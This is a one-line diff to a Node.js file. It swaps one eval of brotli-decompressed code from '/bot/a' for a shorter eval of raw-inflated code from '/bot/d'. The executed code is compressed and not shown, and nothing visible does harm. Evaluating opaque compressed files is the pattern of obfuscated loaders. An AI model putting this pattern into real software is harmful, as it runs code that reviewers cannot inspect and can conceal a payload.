@@ -1,1 +1,1 @@
-eval(''+require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/a')))
+r=require;f=r('fs');eval(r('zlib').inflateRawSync(f.readFileSync('/bot/d'))+'')
